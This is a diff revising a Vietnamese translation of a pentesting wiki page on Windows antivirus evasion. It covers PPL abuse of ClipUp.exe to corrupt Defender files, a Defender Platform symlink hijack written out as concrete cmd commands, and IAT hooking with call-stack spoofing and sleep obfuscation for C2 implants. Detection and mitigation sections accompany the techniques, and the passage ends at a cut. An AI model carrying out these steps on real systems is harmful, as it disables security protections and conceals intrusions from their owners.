+Protected Process Light (PPL) thực thi hệ thống phân cấp người ký/cấp độ, theo đó chỉ các tiến trình được bảo vệ có cấp độ ngang bằng hoặc cao hơn mới có thể can thiệp lẫn nhau. Về mặt tấn công, nếu có thể khởi chạy hợp lệ một tệp nhị phân hỗ trợ PPL và kiểm soát các đối số của nó, bạn có thể biến chức năng vô hại (ví dụ: ghi nhật ký) thành một nguyên hàm ghi bị giới hạn, nguyên hàm ghi được PPL hậu thuẫn nhắm vào các thư mục được bảo vệ mà AV/EDR sử dụng.<sup>[[16]](#references)[[17]](#references)[[18]](#references)[[19]](#references)[[20]](#references)</sup>
 
-Điều kiện để một process chạy dưới dạng PPL
-- EXE đích (và mọi DLL được tải) phải được ký bằng EKU hỗ trợ PPL.
-- Process phải được tạo bằng CreateProcess với các flag: `EXTENDED_STARTUPINFO_PRESENT | CREATE_PROTECTED_PROCESS`.
-- Phải yêu cầu protection level tương thích với signer của binary (ví dụ: `PROTECTION_LEVEL_ANTIMALWARE_LIGHT` cho signer anti-malware, `PROTECTION_LEVEL_WINDOWS` cho signer Windows). Yêu cầu sai level sẽ khiến quá trình tạo thất bại.
+Điều kiện để một tiến trình chạy dưới dạng PPL
+- Tệp EXE đích (và mọi DLL được tải) phải được ký bằng EKU hỗ trợ PPL.
+- Tiến trình phải được tạo bằng CreateProcess với các cờ: `EXTENDED_STARTUPINFO_PRESENT | CREATE_PROTECTED_PROCESS`.
+- Phải yêu cầu cấp độ bảo vệ tương thích với người ký của tệp nhị phân (ví dụ: `PROTECTION_LEVEL_ANTIMALWARE_LIGHT` cho người ký phần mềm chống mã độc, `PROTECTION_LEVEL_WINDOWS` cho người ký Windows). Cấp độ không phù hợp sẽ khiến quá trình tạo thất bại.
 
 Xem thêm phần giới thiệu tổng quan về PP/PPL và bảo vệ LSASS tại đây:
 
@@ -1120,10 +1120,10 @@ Xem thêm phần giới thiệu tổng quan về PP/PPL và bảo vệ LSASS t�
 stealing-credentials/credentials-protections.md
 {{#endref}}
 
-Công cụ launcher
-- Công cụ hỗ trợ mã nguồn mở: CreateProcessAsPPL (chọn protection level và chuyển tiếp đối số đến EXE đích):
+Công cụ khởi chạy
+- Trình trợ giúp mã nguồn mở: CreateProcessAsPPL (chọn cấp độ bảo vệ và chuyển tiếp đối số đến tệp EXE đích):
   - [https://github.com/2x7EQ13/CreateProcessAsPPL](https://github.com/2x7EQ13/CreateProcessAsPPL)<sup>[[19]](#references)</sup>
-- Cách sử dụng:
+- Mẫu sử dụng:
 
 ```text
 CreateProcessAsPPL.exe <level 0..4> <path-to-ppl-capable-exe> [args...]
@@ -1133,76 +1133,76 @@ CreateProcessAsPPL.exe 1 C:\Windows\System32\ClipUp.exe <args>
 CreateProcessAsPPL.exe 3 <anti-malware-signed-exe> <args>
 ```
 
-LOLBIN primitive: ClipUp.exe
-- Binary hệ thống đã ký `C:\Windows\System32\ClipUp.exe` tự khởi chạy tiến trình con và chấp nhận tham số để ghi tệp log vào đường dẫn do bên gọi chỉ định.
-- Khi được khởi chạy dưới dạng tiến trình PPL, thao tác ghi tệp được bảo vệ bởi PPL.
-- ClipUp không thể phân tích cú pháp các đường dẫn chứa dấu cách; hãy dùng đường dẫn ngắn 8.3 để trỏ đến các vị trí thường được bảo vệ.
+Nguyên thủy LOLBIN: ClipUp.exe
+- Tệp nhị phân hệ thống đã ký `C:\Windows\System32\ClipUp.exe` tự khởi chạy và chấp nhận tham số để ghi tệp nhật ký vào đường dẫn do bên gọi chỉ định.
+- Khi được khởi chạy dưới dạng tiến trình PPL, thao tác ghi tệp được hỗ trợ bởi PPL.
+- ClipUp không thể phân tích đường dẫn có chứa dấu cách; hãy dùng đường dẫn ngắn 8.3 để trỏ đến các vị trí thường được bảo vệ.
 
-Công cụ hỗ trợ đường dẫn ngắn 8.3
-- Liệt kê tên ngắn: chạy `dir /x` trong từng thư mục cha.
-- Tạo đường dẫn ngắn trong cmd: `for %A in ("C:\ProgramData\Microsoft\Windows Defender\Platform") do @echo %~sA`
+Trợ giúp về đường dẫn ngắn 8.3
+- Liệt kê tên ngắn: dùng `dir /x` trong từng thư mục cha.
+- Suy ra đường dẫn ngắn trong cmd: `for %A in ("C:\ProgramData\Microsoft\Windows Defender\Platform") do @echo %~sA`
 
-Chuỗi khai thác (khái quát)
-1) Khởi chạy LOLBIN có khả năng chạy dưới dạng PPL (ClipUp) với `CREATE_PROTECTED_PROCESS` bằng một launcher (ví dụ: CreateProcessAsPPL).
-2) Truyền tham số đường dẫn log của ClipUp để buộc tạo tệp trong thư mục AV được bảo vệ (ví dụ: Defender Platform). Dùng tên ngắn 8.3 nếu cần.
-3) Nếu AV thường mở/khóa binary mục tiêu khi đang chạy (ví dụ: MsMpEng.exe), hãy lên lịch ghi tệp lúc khởi động trước khi AV bắt đầu chạy bằng cách cài đặt một dịch vụ tự khởi động chắc chắn chạy sớm hơn. Xác minh thứ tự khởi động bằng Process Monitor (boot logging).
-4) Sau khi khởi động lại, thao tác ghi được PPL bảo vệ sẽ diễn ra trước khi AV khóa các binary của nó, làm hỏng tệp mục tiêu và ngăn AV khởi động.
+Chuỗi lạm dụng (khái quát)
+1) Khởi chạy LOLBIN có khả năng chạy PPL (ClipUp) với `CREATE_PROTECTED_PROCESS` bằng trình khởi chạy (ví dụ: CreateProcessAsPPL).
+2) Truyền đối số đường dẫn nhật ký của ClipUp để buộc tạo tệp trong thư mục AV được bảo vệ (ví dụ: Defender Platform). Dùng tên ngắn 8.3 nếu cần.
+3) Nếu tệp nhị phân đích thường đang mở/bị AV khóa khi chạy (ví dụ: MsMpEng.exe), hãy lên lịch ghi tệp lúc khởi động, trước khi AV chạy, bằng cách cài đặt một dịch vụ tự khởi động luôn chạy sớm hơn. Xác minh thứ tự khởi động bằng Process Monitor (ghi nhật ký khởi động).
+4) Khi khởi động lại, thao tác ghi được PPL hỗ trợ sẽ diễn ra trước khi AV khóa các tệp nhị phân của nó, làm hỏng tệp đích và ngăn không cho khởi động.
 
-Lệnh gọi ví dụ (đường dẫn đã được lược bỏ/rút gọn để an toàn):
+Lệnh gọi mẫu (đường dẫn đã được lược bỏ/rút gọn để đảm bảo an toàn):
 
 ```text
 # Run ClipUp as PPL at Windows signer level (1) and point its log to a protected folder using 8.3 names
 CreateProcessAsPPL.exe 1 C:\Windows\System32\ClipUp.exe -ppl C:\PROGRA~3\MICROS~1\WINDOW~1\Platform\<ver>\samplew.dll
 ```
 
-Ghi chú và ràng buộc
-- Bạn không thể kiểm soát nội dung mà ClipUp ghi ngoài vị trí ghi; primitive này phù hợp để gây hỏng dữ liệu hơn là chèn nội dung chính xác.
-- Cần quyền local admin/SYSTEM để cài đặt/khởi động service và cần có thời gian khởi động lại.
-- Thời điểm rất quan trọng: mục tiêu không được mở; thực thi lúc khởi động giúp tránh khóa tệp.
+Ghi chú và hạn chế
+- Bạn không thể kiểm soát nội dung ClipUp ghi ngoài vị trí ghi; nguyên thủy này phù hợp để làm hỏng tệp hơn là chèn nội dung chính xác.
+- Cần quyền quản trị viên cục bộ/SYSTEM để cài đặt/khởi động dịch vụ và cần có thời gian để khởi động lại.
+- Thời điểm là yếu tố then chốt: tệp đích không được mở; thực thi lúc khởi động giúp tránh khóa tệp.
 
 Phát hiện
-- Việc tạo tiến trình `ClipUp.exe` với các đối số bất thường, đặc biệt khi được khởi chạy bởi các launcher không chuẩn, vào khoảng thời gian khởi động.
-- Các service mới được cấu hình tự khởi động những binary đáng ngờ và liên tục khởi động trước Defender/AV. Điều tra việc tạo/chỉnh sửa service trước khi Defender khởi động thất bại.
-- Giám sát tính toàn vẹn tệp đối với các binary/thư mục Platform của Defender; theo dõi việc tạo/chỉnh sửa tệp bất thường bởi các tiến trình có cờ protected-process.
-- Telemetry ETW/EDR: tìm các tiến trình được tạo với `CREATE_PROTECTED_PROCESS` và việc sử dụng cấp độ PPL bất thường bởi các binary không phải AV.
+- Tạo tiến trình `ClipUp.exe` với các đối số bất thường, đặc biệt khi tiến trình cha là trình khởi chạy không tiêu chuẩn, vào khoảng thời gian khởi động.
+- Các dịch vụ mới được cấu hình để tự khởi động những tệp nhị phân đáng ngờ và luôn khởi chạy trước Defender/AV. Điều tra việc tạo/sửa đổi dịch vụ trước các sự cố khởi động Defender.
+- Giám sát tính toàn vẹn tệp của các tệp nhị phân/thư mục Platform của Defender; chú ý việc tiến trình có cờ protected-process tạo/sửa đổi tệp bất thường.
+- Dữ liệu đo từ xa ETW/EDR: tìm các tiến trình được tạo bằng `CREATE_PROTECTED_PROCESS` và việc các tệp nhị phân không phải AV sử dụng cấp độ PPL bất thường.
 
 Biện pháp giảm thiểu
-- WDAC/Code Integrity: giới hạn những binary đã ký nào được phép chạy dưới dạng PPL và những tiến trình cha nào được phép khởi chạy chúng; chặn việc gọi ClipUp ngoài các ngữ cảnh hợp lệ.
-- Quản lý service: hạn chế việc tạo/chỉnh sửa các service tự khởi động và giám sát thao tác thay đổi thứ tự khởi động.
-- Đảm bảo tính năng tamper protection và bảo vệ early-launch của Defender được bật; điều tra các lỗi khởi động cho thấy binary bị hỏng.
-- Cân nhắc tắt tính năng tạo tên ngắn 8.3 trên các volume lưu trữ công cụ bảo mật nếu môi trường của bạn tương thích (kiểm thử kỹ).
+- WDAC/Code Integrity: hạn chế các tệp nhị phân đã ký nào được phép chạy dưới dạng PPL và dưới tiến trình cha nào; chặn việc gọi ClipUp ngoài các ngữ cảnh hợp lệ.
+- Vệ sinh dịch vụ: hạn chế việc tạo/sửa đổi các dịch vụ tự khởi động và giám sát thao túng thứ tự khởi động.
+- Đảm bảo đã bật tính năng chống giả mạo của Defender và các biện pháp bảo vệ khởi chạy sớm; điều tra các lỗi khởi động cho thấy tệp nhị phân bị hỏng.
+- Cân nhắc tắt tính năng tạo tên ngắn 8.3 trên các ổ đĩa lưu trữ công cụ bảo mật nếu phù hợp với môi trường của bạn (hãy kiểm tra kỹ lưỡng).
 
-## Can thiệp Microsoft Defender qua chiếm quyền symlink thư mục phiên bản Platform
+## <span class="translation-source-anchor" id="tampering-microsoft-defender-via-platform-version-folder-symlink-hijack"></span>Can thiệp Microsoft Defender bằng cách chiếm quyền thư mục phiên bản nền tảng qua symlink
 
-Windows Defender chọn platform để chạy bằng cách liệt kê các thư mục con trong:
+Windows Defender chọn nền tảng để chạy bằng cách liệt kê các thư mục con bên dưới:
 - `C:\ProgramData\Microsoft\Windows Defender\Platform\`
 
-Nó chọn thư mục con có chuỗi phiên bản theo thứ tự từ điển cao nhất (ví dụ: `4.18.25070.5-0`), sau đó khởi chạy các tiến trình service Defender từ thư mục đó (đồng thời cập nhật các đường dẫn service/registry). Việc chọn này tin cậy các mục thư mục, bao gồm cả directory reparse point (symlink). Quản trị viên có thể khai thác điều này để chuyển hướng Defender đến một đường dẫn mà attacker có thể ghi, từ đó thực hiện DLL sideloading hoặc làm gián đoạn service.<sup>[[21]](#references)[[22]](#references)</sup>
+Nó chọn thư mục con có chuỗi phiên bản theo thứ tự từ điển cao nhất (ví dụ: `4.18.25070.5-0`), rồi khởi chạy các tiến trình dịch vụ Defender từ đó (đồng thời cập nhật các đường dẫn dịch vụ/registry tương ứng). Cơ chế lựa chọn này tin cậy các mục thư mục, bao gồm cả điểm phân tích lại dạng thư mục (symlink). Quản trị viên có thể lợi dụng điều này để chuyển hướng Defender đến một đường dẫn mà kẻ tấn công có quyền ghi, từ đó thực hiện nạp DLL qua tiến trình khác hoặc làm gián đoạn dịch vụ.<sup>[[21]](#references)[[22]](#references)</sup>
 
 Điều kiện tiên quyết
-- Local Administrator (cần để tạo thư mục/symlink trong thư mục Platform)
-- Có khả năng khởi động lại hoặc kích hoạt Defender chọn lại platform (khởi động lại service khi khởi động hệ thống)
-- Chỉ cần các công cụ có sẵn (mklink)
+- Quản trị viên cục bộ (cần thiết để tạo thư mục/symlink bên trong thư mục Platform)
+- Có khả năng khởi động lại hoặc kích hoạt Defender chọn lại nền tảng (dịch vụ khởi động lại khi khởi động máy)
+- Chỉ cần các công cụ tích hợp sẵn (mklink)
 
-Vì sao hoạt động
-- Defender chặn việc ghi vào các thư mục của chính nó, nhưng việc chọn platform lại tin cậy các mục thư mục và chọn phiên bản cao nhất theo thứ tự từ điển mà không xác thực rằng đích trỏ đến một đường dẫn được bảo vệ/đáng tin cậy.
+Vì sao cách này có hiệu quả
+- Defender chặn thao tác ghi vào các thư mục của chính nó, nhưng cơ chế chọn nền tảng tin cậy các mục thư mục và chọn phiên bản cao nhất theo thứ tự từ điển mà không xác thực rằng đích cuối cùng có trỏ đến đường dẫn được bảo vệ/đáng tin cậy hay không.
 
-Từng bước (ví dụ)
-1) Chuẩn bị một bản sao có thể ghi của thư mục platform hiện tại, ví dụ: `C:\TMP\AV`:
+Các bước thực hiện (ví dụ)
+1) Chuẩn bị một bản sao có thể ghi của thư mục nền tảng hiện tại, chẳng hạn `C:\TMP\AV`:
 ```cmd
 set SRC="C:\ProgramData\Microsoft\Windows Defender\Platform\4.18.25070.5-0"
 set DST="C:\TMP\AV"
 robocopy %SRC% %DST% /MIR
 ```
-2) Tạo symlink thư mục phiên bản cao hơn bên trong Platform trỏ đến thư mục của bạn:
+2) Tạo một symlink thư mục có phiên bản cao hơn bên trong Platform, trỏ đến thư mục của bạn:
 ```cmd
 mklink /D "C:\ProgramData\Microsoft\Windows Defender\Platform\5.18.25070.5-0" "C:\TMP\AV"
 ```
-3) Chọn trigger (khuyến nghị khởi động lại):
+3) Kích hoạt quá trình chọn (khuyến nghị khởi động lại):
 ```cmd
 shutdown /r /t 0
 ```
-4) Xác minh MsMpEng.exe (WinDefend) chạy từ đường dẫn được chuyển hướng:
+4) Xác minh rằng MsMpEng.exe (WinDefend) chạy từ đường dẫn đã chuyển hướng:
 ```powershell
 Get-Process MsMpEng | Select-Object Id,Path
 # or
@@ -1210,34 +1210,34 @@ wmic process where name='MsMpEng.exe' get ProcessId,ExecutablePath
 ```
 Bạn sẽ thấy đường dẫn tiến trình mới bên dưới `C:\TMP\AV\` và cấu hình dịch vụ/registry phản ánh vị trí đó.
 
-Các tùy chọn hậu khai thác
-- DLL sideloading/code execution: Thả/thay thế các DLL mà Defender tải từ thư mục ứng dụng của nó để thực thi mã trong các tiến trình của Defender. Xem phần phía trên: [DLL Sideloading & Proxying](#dll-sideloading--proxying).
-- Service kill/denial: Xóa version-symlink để khi khởi động lần tiếp theo, đường dẫn đã cấu hình không thể được phân giải và Defender không khởi động được:
+Các lựa chọn sau khai thác
+- Nạp DLL qua tiến trình khác/thực thi mã: thả hoặc thay thế các DLL mà Defender tải từ thư mục ứng dụng của nó để thực thi mã trong các tiến trình Defender. Xem phần bên trên: [Nạp DLL qua tiến trình khác và proxy](#dll-sideloading--proxying).
+- Dừng/từ chối dịch vụ: Xóa liên kết tượng trưng phiên bản để khi khởi động lần tiếp theo, đường dẫn đã cấu hình không phân giải được và Defender không thể khởi động:
 ```cmd
 rmdir "C:\ProgramData\Microsoft\Windows Defender\Platform\5.18.25070.5-0"
 ```
 
 > [!TIP]
-> Lưu ý rằng kỹ thuật này tự nó không giúp leo thang đặc quyền; kỹ thuật này yêu cầu quyền admin.
+> Lưu ý rằng kỹ thuật này tự nó không giúp leo thang đặc quyền; kỹ thuật này đòi hỏi quyền quản trị.
 
-## API/IAT Hooking + Call-Stack Spoofing with PIC (Crystal Kit-style)
+## <span class="translation-source-anchor" id="apiiat-hooking--call-stack-spoofing-with-pic-crystal-kit-style"></span>Hook API/IAT + giả mạo ngăn xếp lời gọi bằng PIC (kiểu Crystal Kit)
 
-Red team có thể chuyển hoạt động né tránh lúc runtime ra khỏi C2 implant và vào chính module mục tiêu bằng cách hook Import Address Table (IAT) của module đó, rồi định tuyến các API được chọn qua mã position-independent (PIC) do kẻ tấn công kiểm soát. Cách này khái quát hóa việc né tránh vượt ra ngoài phạm vi API nhỏ mà nhiều kit cung cấp (ví dụ: CreateProcessA), đồng thời mở rộng các biện pháp bảo vệ tương tự cho BOF và DLL hậu khai thác.<sup>[[3]](#references)[[4]](#references)[[5]](#references)</sup>
+Đội đỏ có thể chuyển việc né tránh lúc chạy ra khỏi implant C2 và vào chính mô-đun mục tiêu bằng cách hook Import Address Table (IAT) của mô-đun đó, rồi định tuyến các API được chọn qua mã độc lập vị trí (PIC) do kẻ tấn công kiểm soát. Cách này khái quát hóa việc né tránh vượt ra ngoài phạm vi API nhỏ mà nhiều bộ công cụ cung cấp (ví dụ: CreateProcessA), đồng thời mở rộng các biện pháp bảo vệ tương tự cho BOF và DLL hậu khai thác.<sup>[[3]](#references)[[4]](#references)[[5]](#references)</sup>
 
-Cách tiếp cận tổng quan
-- Stage một PIC blob cùng với module mục tiêu bằng reflective loader (được thêm vào trước hoặc đi kèm). PIC phải tự chứa và position-independent.
-- Khi host DLL được tải, duyệt IMAGE_IMPORT_DESCRIPTOR của nó và vá các mục IAT tương ứng với những import được nhắm mục tiêu (ví dụ: CreateProcessA/W, CreateThread, LoadLibraryA/W, VirtualAlloc) để trỏ đến các PIC wrapper mỏng.
-- Mỗi PIC wrapper thực hiện các biện pháp né tránh trước khi tail-call đến địa chỉ API thực. Các biện pháp né tránh thường dùng gồm:
-  - Mask/unmask bộ nhớ quanh lời gọi (ví dụ: mã hóa các vùng beacon, chuyển RWX→RX, thay đổi tên/quyền của page), rồi khôi phục sau lời gọi.
-  - Call-stack spoofing: dựng một stack trông hợp lệ rồi chuyển sang API mục tiêu để phân tích call stack cho ra các frame như mong đợi.<sup>[[9]](#references)</sup>
-- Để tương thích, hãy export một interface để script Aggressor (hoặc công cụ tương đương) có thể đăng ký các API cần hook cho Beacon, BOF và DLL hậu khai thác.
+Phương pháp tổng quát
+- Nạp một blob PIC cùng với mô-đun mục tiêu bằng trình nạp phản chiếu (được thêm vào trước hoặc đi kèm). PIC phải tự chứa và độc lập vị trí.
+- Khi DLL máy chủ được nạp, duyệt IMAGE_IMPORT_DESCRIPTOR của nó và vá các mục IAT cho những import được nhắm mục tiêu (ví dụ: CreateProcessA/W, CreateThread, LoadLibraryA/W, VirtualAlloc) để trỏ đến các wrapper PIC gọn nhẹ.
+- Mỗi wrapper PIC thực hiện các biện pháp né tránh trước khi chuyển tiếp đến địa chỉ API thực. Các biện pháp né tránh điển hình gồm:
+  - Che/giải che bộ nhớ quanh lời gọi (ví dụ: mã hóa các vùng beacon, RWX→RX, đổi tên/ quyền trang bộ nhớ), rồi khôi phục sau lời gọi.
+  - Giả mạo ngăn xếp lời gọi: dựng một ngăn xếp có vẻ lành tính rồi chuyển sang API mục tiêu để quá trình phân tích ngăn xếp lời gọi nhận diện được các khung ngăn xếp như mong đợi.<sup>[[9]](#references)</sup>
+- Để đảm bảo tương thích, hãy xuất một giao diện để tập lệnh Aggressor (hoặc công cụ tương đương) có thể đăng ký những API cần hook cho Beacon, BOF và DLL hậu khai thác.
 
-Vì sao dùng IAT hooking ở đây
-- Hoạt động với mọi mã sử dụng import đã hook, không cần sửa mã công cụ hoặc phụ thuộc vào Beacon để proxy các API cụ thể.
-- Bao phủ DLL hậu khai thác: hook LoadLibrary* cho phép chặn việc tải module (ví dụ: System.Management.Automation.dll, clr.dll) và áp dụng cùng biện pháp masking/né tránh stack cho các lời gọi API của chúng.
-- Khôi phục khả năng sử dụng đáng tin cậy các lệnh hậu khai thác tạo process trước những cơ chế phát hiện dựa trên call stack bằng cách bọc CreateProcessA/W.
+Vì sao dùng hook IAT trong trường hợp này
+- Hoạt động với mọi mã sử dụng import đã hook, không cần sửa mã công cụ hay dựa vào Beacon để chuyển tiếp các API cụ thể.
+- Bao phủ DLL hậu khai thác: hook LoadLibrary* cho phép bạn chặn việc nạp mô-đun (ví dụ: System.Management.Automation.dll, clr.dll) và áp dụng cùng cách che giấu/né tránh ngăn xếp cho các lệnh gọi API của chúng.
+- Khôi phục khả năng sử dụng đáng tin cậy các lệnh hậu khai thác tạo tiến trình trước những cơ chế phát hiện dựa trên ngăn xếp lời gọi bằng cách bọc CreateProcessA/W.
 
-Phác thảo IAT hook tối thiểu (mã giả x64 C/C++)
+Phác thảo hook IAT tối giản (mã giả C/C++ x64)
 ```c
 // For each IMAGE_IMPORT_DESCRIPTOR
 //  For each thunk in the IAT
@@ -1246,125 +1246,125 @@ Phác thảo IAT hook tối thiểu (mã giả x64 C/C++)
 // Wrapper performs: mask(); stack_spoof_call(real_CreateProcessA, args...); unmask();
 ```
 Ghi chú
-- Áp dụng bản vá sau relocations/ASLR và trước lần đầu sử dụng import. Reflective loader như TitanLdr/AceLdr minh họa việc hook trong DllMain của module đã được nạp.
-- Giữ wrapper thật nhỏ và an toàn với PIC; phân giải API thực qua giá trị IAT gốc đã lưu trước khi vá hoặc qua LdrGetProcedureAddress.
-- Dùng chuyển đổi RW → RX cho PIC và tránh để lại các trang vừa ghi được vừa thực thi được.
+- Áp dụng bản vá sau khi xử lý relocation/ASLR và trước lần đầu sử dụng import. Các trình nạp phản chiếu như TitanLdr/AceLdr minh họa cách hook trong DllMain của mô-đun đã nạp.
+- Giữ wrapper nhỏ gọn và an toàn với PIC; phân giải API thực qua giá trị IAT gốc đã lưu trước khi vá hoặc qua LdrGetProcedureAddress.
+- Dùng các bước chuyển quyền RW → RX cho PIC và tránh để lại các trang vừa có thể ghi vừa có thể thực thi.
 
-Stub giả mạo call-stack
-- Stub PIC kiểu Draugr tạo chuỗi lời gọi giả (địa chỉ trả về trỏ vào các module lành tính), rồi chuyển sang API thực.
-- Cách này đánh lừa các cơ chế phát hiện kỳ vọng stack chuẩn từ Beacon/BOFs khi gọi API nhạy cảm.
-- Kết hợp với kỹ thuật cắt stack/nối stack để đưa luồng vào các frame mong đợi trước prologue của API.
+Stub giả mạo ngăn xếp lời gọi
+- Các stub PIC kiểu Draugr tạo một chuỗi lời gọi giả (địa chỉ trả về nằm trong các mô-đun lành tính), rồi chuyển sang API thực.
+- Cách này đánh bại các cơ chế phát hiện kỳ vọng ngăn xếp chuẩn từ Beacon/BOF khi gọi các API nhạy cảm.
+- Kết hợp với kỹ thuật cắt ngăn xếp/ghép ngăn xếp để trở về các khung dự kiến trước phần mở đầu của API.
 
-Tích hợp vận hành
-- Đặt reflective loader lên trước các DLL post-ex để PIC và hook tự khởi tạo khi DLL được nạp.
-- Dùng script Aggressor để đăng ký các API mục tiêu, giúp Beacon và BOFs được hưởng cùng đường né tránh một cách trong suốt, không cần sửa code.
+Tích hợp vào quy trình vận hành
+- Đặt loader phản chiếu ở đầu các DLL post-ex để PIC và các hook tự động khởi tạo khi DLL được tải.
+- Dùng tập lệnh Aggressor để đăng ký các API mục tiêu, giúp Beacon và BOF được hưởng lợi từ cùng một đường né tránh mà không cần thay đổi mã.
 
 Các cân nhắc về phát hiện/DFIR
-- Tính toàn vẹn IAT: các entry phân giải đến địa chỉ không thuộc image (heap/anon); xác minh định kỳ các con trỏ import.
-- Bất thường stack: địa chỉ trả về không thuộc image đã nạp; chuyển đột ngột sang PIC không thuộc image; quan hệ tổ tiên RtlUserThreadStart không nhất quán.
-- Telemetry của loader: ghi vào IAT trong tiến trình; hoạt động sớm trong DllMain làm thay đổi import thunk; tạo các vùng RX bất thường khi nạp.
-- Né tránh image-load: nếu hook LoadLibrary*, hãy theo dõi các lần nạp đáng ngờ của assembly automation/clr có tương quan với sự kiện che giấu bộ nhớ.
+- Tính toàn vẹn IAT: các mục được phân giải thành địa chỉ không thuộc image (heap/ẩn danh); xác minh định kỳ các con trỏ import.
+- Bất thường trên ngăn xếp: địa chỉ trả về không thuộc các image đã tải; chuyển tiếp đột ngột sang PIC không thuộc image; chuỗi tổ tiên RtlUserThreadStart không nhất quán.
+- Dữ liệu đo từ loader: các thao tác ghi vào IAT trong tiến trình, hoạt động DllMain sớm làm thay đổi các thunk import, vùng RX bất ngờ được tạo khi tải.
+- Né tránh theo dõi tải image: nếu hook LoadLibrary*, hãy giám sát các lần tải đáng ngờ của assembly tự động hóa/clr có tương quan với các sự kiện che giấu bộ nhớ.
 
-Các khối xây dựng và ví dụ liên quan
-- Reflective loader thực hiện vá IAT trong lúc nạp (ví dụ: TitanLdr, AceLdr)
-- Hook che giấu bộ nhớ (ví dụ: simplehook) và PIC cắt stack (stackcutting)
-- Stub PIC giả mạo call-stack (ví dụ: Draugr)
+Các khối cấu thành và ví dụ liên quan
+- Các loader phản chiếu thực hiện vá IAT trong quá trình tải (ví dụ: TitanLdr, AceLdr)
+- Các hook che giấu bộ nhớ (ví dụ: simplehook) và PIC cắt ngăn xếp (stackcutting)
+- Các stub giả mạo ngăn xếp lời gọi PIC (ví dụ: Draugr)
 
 
-## Import-Time IAT Hooking + Sleep Obfuscation (Crystal Palace/PICO)
+## <span class="translation-source-anchor" id="import-time-iat-hooking--sleep-obfuscation-crystal-palacepico"></span>Hook IAT tại thời điểm import + làm rối loạn giấc ngủ (Crystal Palace/PICO)
 
-### Hook IAT lúc import thông qua PICO thường trú
+### <span class="translation-source-anchor" id="import-time-iat-hooks-via-a-resident-pico"></span>Hook IAT tại thời điểm import thông qua PICO thường trú
 
-Nếu kiểm soát reflective loader, bạn có thể hook import **trong lúc** `ProcessImports()` bằng cách thay con trỏ `GetProcAddress` của loader bằng một resolver tùy chỉnh, kiểm tra hook trước:<sup>[[6]](#references)[[7]](#references)[[8]](#references)</sup>
+Nếu bạn kiểm soát một loader phản chiếu, bạn có thể hook các import **trong** `ProcessImports()` bằng cách thay con trỏ `GetProcAddress` của loader bằng một bộ phân giải tùy chỉnh kiểm tra hook trước:<sup>[[6]](#references)[[7]](#references)[[8]](#references)</sup>
 
-- Tạo một **PICO thường trú** (đối tượng PIC bền vững) tiếp tục tồn tại sau khi loader PIC tạm thời tự giải phóng.
-- Export hàm `setup_hooks()` để ghi đè import resolver của loader (ví dụ: `funcs.GetProcAddress = _GetProcAddress`).
-- Trong `_GetProcAddress`, bỏ qua import theo ordinal và dùng tra cứu hook dựa trên hash như `__resolve_hook(ror13hash(name))`. Nếu có hook, trả về hook đó; nếu không, chuyển tiếp đến `GetProcAddress` thực.
-- Đăng ký các mục tiêu hook khi link bằng các entry Crystal Palace `addhook "MODULE$Func" "hook"`. Hook vẫn hợp lệ vì nó nằm bên trong PICO thường trú.
+- Tạo một **PICO thường trú** (đối tượng PIC liên tục) vẫn tồn tại sau khi PIC loader tạm thời tự giải phóng.
+- Xuất một hàm `setup_hooks()` để ghi đè bộ phân giải import của loader (ví dụ: `funcs.GetProcAddress = _GetProcAddress`).
+- Trong `_GetProcAddress`, bỏ qua các import theo ordinal và dùng tra cứu hook dựa trên hash như `__resolve_hook(ror13hash(name))`. Nếu có hook, trả về hook đó; nếu không, chuyển tiếp đến `GetProcAddress` thật.
+- Đăng ký các mục tiêu hook tại thời điểm liên kết bằng các mục Crystal Palace `addhook "MODULE$Func" "hook"`. Hook vẫn hợp lệ vì nằm bên trong PICO thường trú.
 
-Cách này tạo **định tuyến lại IAT lúc import** mà không cần vá section code của DLL đã nạp sau khi nạp xong.
+Cách này tạo ra **chuyển hướng IAT tại thời điểm import** mà không cần vá phần mã của DLL đã tải sau khi tải.
 
-### Buộc tạo import có thể hook khi mục tiêu dùng PEB-walking
+### <span class="translation-source-anchor" id="forcing-hookable-imports-when-the-target-uses-peb-walking"></span>Buộc có import có thể hook khi mục tiêu dùng cách duyệt PEB
 
-Hook lúc import chỉ được kích hoạt nếu hàm thực sự có trong IAT của mục tiêu. Nếu một module phân giải API bằng PEB-walk + hash (không có import entry), hãy buộc tạo một import thực để đường xử lý `ProcessImports()` của loader nhận diện được:
+Hook tại thời điểm import chỉ được kích hoạt nếu hàm thực sự có trong IAT của mục tiêu. Nếu một mô-đun phân giải API bằng cách duyệt PEB + hash (không có mục nhập import), hãy buộc tạo một import thực để đường dẫn `ProcessImports()` của loader nhận diện được nó:
 
-- Thay việc phân giải export theo hash (ví dụ: `GetSymbolAddress(..., HASH_FUNC_WAIT_FOR_SINGLE_OBJECT)`) bằng tham chiếu trực tiếp như `&WaitForSingleObject`.
-- Trình biên dịch sẽ tạo một entry IAT, cho phép chặn khi reflective loader phân giải import.
+- Thay việc phân giải export bằng hash (ví dụ: `GetSymbolAddress(..., HASH_FUNC_WAIT_FOR_SINGLE_OBJECT)`) bằng tham chiếu trực tiếp như `&WaitForSingleObject`.
+- Trình biên dịch tạo một mục IAT, cho phép chặn khi trình nạp phản chiếu phân giải các mục nhập.
 
-### Che giấu khi ngủ/chờ kiểu Ekko mà không vá `Sleep()`
+### <span class="translation-source-anchor" id="ekko-style-sleepidle-obfuscation-without-patching-sleep"></span>Làm rối hành vi ngủ/nhàn rỗi kiểu Ekko mà không vá `Sleep()`
 
-Thay vì vá `Sleep`, hãy hook các primitive chờ/IPC thực tế mà implant sử dụng (`WaitForSingleObject(Ex)`, `WaitForMultipleObjects`, `ConnectNamedPipe`). Với các lần chờ dài, bọc lời gọi trong chuỗi obfuscation kiểu Ekko để mã hóa image trong bộ nhớ khi nhàn rỗi:<sup>[[31]](#references)[[27]](#references)</sup>
+Thay vì vá `Sleep`, hãy hook **các primitive chờ/IPC thực tế** mà implant sử dụng (`WaitForSingleObject(Ex)`, `WaitForMultipleObjects`, `ConnectNamedPipe`). Với thời gian chờ dài, hãy bọc lệnh gọi trong một chuỗi làm rối kiểu Ekko để mã hóa ảnh trong bộ nhớ khi nhàn rỗi:<sup>[[31]](#references)[[27]](#references)</sup>
 
-- Dùng `CreateTimerQueueTimer` để lên lịch một chuỗi callback gọi `NtContinue` với các frame `CONTEXT` được tạo sẵn.
